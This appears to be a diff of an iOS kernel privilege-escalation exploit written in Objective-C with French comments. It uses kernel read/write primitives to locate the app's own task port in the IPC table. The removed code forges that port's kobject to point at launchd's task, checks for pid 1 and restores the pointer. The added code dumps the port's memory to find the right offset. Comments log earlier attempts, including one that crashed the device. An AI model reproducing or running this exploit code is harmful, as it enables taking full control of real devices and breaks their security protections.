@@ -1646,23 +1646,18 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         @"B1 SKIP scratch test (v89: proven 5x, saves ~6 ops) scratch=%#llx",
         scratch]];
 
-    // v124: B1b -- forge par le KOBJECT, sans aucune signature.
+    // v125: B1b -- MESURE PURE: ou est le kobject du port nomme 0x203 ?
     //
-    // v123 a tue l'appareil: ecrire un pointeur NON SIGNE dans ie_object est fatal,
-    // car le noyau retire la signature avec sa propre cle et obtient une adresse
-    // invalide qu'il dereference.  Le journal s'arrete a S8_TRY, la ligne ecrite
-    // juste avant l'ecriture.  Cette voie est donc abandonnee.
+    // v124 s'est arrete proprement sur sa garde, sans aucune ecriture:
+    //   S7_KOBJ port=0xffffffdfe9a30d60 +0x38=0x50000  isOurTask=0
+    // Or le port lu a task+0x30 avait +0x38 == taskAddr.  Les deux ports sont
+    // donc differents, et +0x38 est un champ a union: kobject pour l'un, autre
+    // chose (0x50000, un label) pour l'autre.
     //
-    // Mesure exploitable: port+0x38 (le kobject) est un pointeur CANONIQUE, non
-    // signe -- verifie en v119/v120/v121 (port+0x38 == taskAddr).  Ecrire dedans
-    // l'adresse de la tache de launchd ne met en jeu aucune signature, et les
-    // deux valeurs sont de vrais objets noyau: il n'y a donc pas de pointeur
-    // invalide a dereferencer.  Le type du port reste IKOT_TASK, donc
-    // convert_port_to_task doit suivre le kobject.
-    //
-    // Sequence: lecture du kobject (controle == taskAddr), ecriture de la tache
-    // de launchd, relecture, pid_for_task + task_threads sur le nom de notre
-    // propre port de tache, puis restauration immediate.
+    // Ce run ne fait que lire: il dump les 0xA0 octets du port nomme par
+    // mach_task_self() et signale le mot qui vaut taskAddr.  Il verifie aussi
+    // que pid_for_task(selfName) renvoie bien notre pid, ce qui confirme que ce
+    // port est un port de tache et que le kobject est simplement ailleurs.
     BOOL escalated = NO;
     BOOL heapWriteOK = YES;
     uint64_t selfPort = 0, ipcSpace = 0, ipcTable = 0;
@@ -1674,8 +1669,6 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     int b1bOps = 0;
     const int B1B_BUDGET = 24;
     const uint32_t kEntrySize = 0x18;
-    const uint32_t kSpaceTableOff = 0x48;
-    const uint32_t kPortKobjectOff = 0x38;
     const uint64_t kVA39 = 0x7FFFFFFFFFULL;
     const uint64_t kSign39 = 0x4000000000ULL;
     // Declares avant le premier goto.
@@ -1687,7 +1680,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     uint64_t topLo = 0, topHi = 0;
     uint64_t rawSpace = 0, space = 0, rawT = 0, table = 0;
     uint64_t objRaw = 0, entryAddr = 0;
-    uint64_t oldKobj = 0;
+    uint64_t portWords[20];
 
     uint64_t (^dec39)(uint64_t) = ^uint64_t(uint64_t raw) {
         uint64_t v = raw & kVA39;
@@ -1706,13 +1699,15 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         return v;
     };
 
+    memset(portWords, 0, sizeof(portWords));
+
     if (p && [self chainLooksLikeKernelPointer:myUcred] && krw_is_f2b_available()) {
 
         // ===== S1: task =====
         krw_kreadbuf(myProcRo + 0x08, &taskAddr, sizeof(taskAddr));
         b1bOps++;
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v124 task=%#llx procRo=%#llx proc=%#llx ops=%d",
+            @"B1b_SYNC v125 task=%#llx procRo=%#llx proc=%#llx ops=%d",
             taskAddr, myProcRo, p, b1bOps]];
         if (![self chainLooksLikeKernelPointer:taskAddr]) {
             [self writeRunLog:@"B1b ABORT bad task"];
@@ -1744,7 +1739,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             goto b1b_done;
         }
 
-        // ===== S3: empreinte + nom de notre port de tache =====
+        // ===== S3: empreinte + nom de notre port =====
         {
             ipc_info_space_t spaceInfo;
             ipc_info_name_array_t tblInfo = 0;
@@ -1797,7 +1792,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             goto b1b_done;
         }
 
-        // ===== S5: notre port de tache, lu dans la table =====
+        // ===== S5: le port nomme par mach_task_self() =====
         {
             entryAddr = table + (uint64_t)selfIdx * kEntrySize;
             uint8_t eb[0x18];
@@ -1824,92 +1819,39 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         ipcSpace = space;
         ipcTable = table;
 
-        // ===== S6: launchd =====
-        if ([self chainLooksLikeKernelPointer:launchdProcRo]) {
-            krw_kreadbuf(launchdProcRo + 0x08, &launchdTask, sizeof(launchdTask));
-            b1bOps++;
-            if ([self chainLooksLikeKernelPointer:launchdTask]) {
-                krw_kreadbuf(launchdTask + 0x30, &launchdPort, sizeof(launchdPort));
-                b1bOps++;
-                if ([self chainLooksLikeKernelPointer:launchdPort]) {
-                    uint64_t kobj = 0;
-                    krw_kreadbuf(launchdPort + kPortKobjectOff, &kobj, sizeof(kobj));
-                    b1bOps++;
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S6_LT ltTask=%#llx ltPort=%#llx kobj=%#llx match=%d ops=%d",
-                        launchdTask, launchdPort, kobj,
-                        (kobj == launchdTask) ? 1 : 0, b1bOps]];
-                    if (kobj != launchdTask) launchdPort = 0;
-                }
-            }
-        }
-        if (![self chainLooksLikeKernelPointer:launchdTask]
-            || ![self chainLooksLikeKernelPointer:launchdPort]) {
-            [self writeRunLog:@"S6 ABORT launchd introuvable"];
-            goto b1b_done;
-        }
-
-        // ===== S7: le kobject de notre port, avant ecriture =====
+        // ===== S6: ce port est-il un port de tache ? (aucune lecture kernel) =====
         {
-            uint64_t kobj = 0;
-            int st = krw_kreadbuf(selfPort + kPortKobjectOff, &kobj, sizeof(kobj));
-            b1bOps++;
-            oldKobj = kobj;
+            int myPid = -1;
+            kern_return_t kr = pid_for_task(selfName, &myPid);
             [self writeRunLog:[NSString stringWithFormat:
-                @"S7_KOBJ port=%#llx +0x%x=%#llx st=%d isOurTask=%d ops=%d",
-                selfPort, kPortKobjectOff, kobj, st,
-                (kobj == taskAddr) ? 1 : 0, b1bOps]];
-            if (st != KRWStatusOK || kobj != taskAddr) {
-                [self writeRunLog:@"S7 ABORT ce port n'est pas un port de tache"];
-                goto b1b_done;
-            }
+                @"S6_PIDFORTASK name=%#010x kr=%d pid=%d getpid=%d",
+                selfName, kr, myPid, getpid()]];
         }
 
-        // ===== S8: ecriture du kobject, relecture, test, restauration =====
+        // ===== S7: dump complet du port 0x00..0x9f (10 fenetres) =====
         {
             [self writeRunLog:[NSString stringWithFormat:
-                @"S8_TRY write port+%#x @%#llx <- ltTask=%#llx",
-                kPortKobjectOff, selfPort + kPortKobjectOff, launchdTask]];
-            int w1 = krw_kwrite64_f2b(selfPort + kPortKobjectOff, launchdTask);
-            b1bOps++;
-            uint64_t rb = 0;
-            krw_kreadbuf(selfPort + kPortKobjectOff, &rb, sizeof(rb));
-            b1bOps++;
+                @"S7_GO read port 0x00..0x9f @%#llx  (taskAddr=%#llx)",
+                selfPort, taskAddr]];
+            int st = krw_kreadbuf(selfPort, portWords, sizeof(portWords));
+            b1bOps += 10;
             [self writeRunLog:[NSString stringWithFormat:
-                @"S8_W ws=%d rb=%#llx rbOK=%d ops=%d",
-                w1, rb, (rb == launchdTask) ? 1 : 0, b1bOps]];
-
-            if (rb == launchdTask) {
-                int ltPid = -1;
-                kern_return_t kr = pid_for_task(selfName, &ltPid);
-                [self writeRunLog:[NSString stringWithFormat:
-                    @"S8_PID kr=%d pid=%d", kr, ltPid]];
-                thread_act_array_t threads = NULL;
-                mach_msg_type_number_t threadCount = 0;
-                kern_return_t kr2 = task_threads(selfName, &threads, &threadCount);
-                [self writeRunLog:[NSString stringWithFormat:
-                    @"S8_THREADS kr=%d count=%u", kr2, threadCount]];
-                if (threads && threadCount > 0) {
-                    vm_deallocate(mach_task_self(), (vm_address_t)threads,
-                        threadCount * sizeof(thread_act_t));
+                @"S7_PORT st=%d ops=%d", st, b1bOps]];
+            for (int i = 0; i < 20; i++) {
+                uint64_t v = portWords[i];
+                NSString *tag = @"";
+                if (!v) tag = @" zero";
+                else if (v == taskAddr) tag = @" =TASK  <<< KOBJECT ?";
+                else if ([self chainLooksLikeKernelPointer:v]) tag = @" kptr";
+                else {
+                    uint64_t d = dec39(v);
+                    if ([self chainLooksLikeKernelPointer:d])
+                        tag = [NSString stringWithFormat:@" dec39=%#llx", d];
+                    else tag = @" notptr";
                 }
-                BOOL ok = (kr == KERN_SUCCESS && ltPid == 1);
                 [self writeRunLog:[NSString stringWithFormat:
-                    @"S8_VERIFY pid=%d threads=%d forge=%@",
-                    (kr == KERN_SUCCESS) ? ltPid : -1,
-                    (kr2 == KERN_SUCCESS) ? (int)threadCount : -1,
-                    ok ? @"CONFIRMED" : @"UNVERIFIED"]];
-                if (ok) {
-                    escalated = YES;
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S8_SUCCESS port launchd = %#010x (kobject route)", selfName]];
-                }
+                    @"S7_PW[%d] port+%#03x=%#llx%@", i, i * 8, v, tag]];
             }
-
-            int r1 = krw_kwrite64_f2b(selfPort + kPortKobjectOff, oldKobj);
-            b1bOps++;
-            [self writeRunLog:[NSString stringWithFormat:
-                @"S8_RESTORE ws=%d obj=%#llx ops=%d", r1, oldKobj, b1bOps]];
         }
 
     b1b_done:;
@@ -1922,7 +1864,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         tblWords = NULL;
     }
     [self append:[NSString stringWithFormat:
-        @"B1b v124: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
+        @"B1b v125: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
         ipcSpace, ipcTable, freeIdx, launchdPort, b1bOps]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
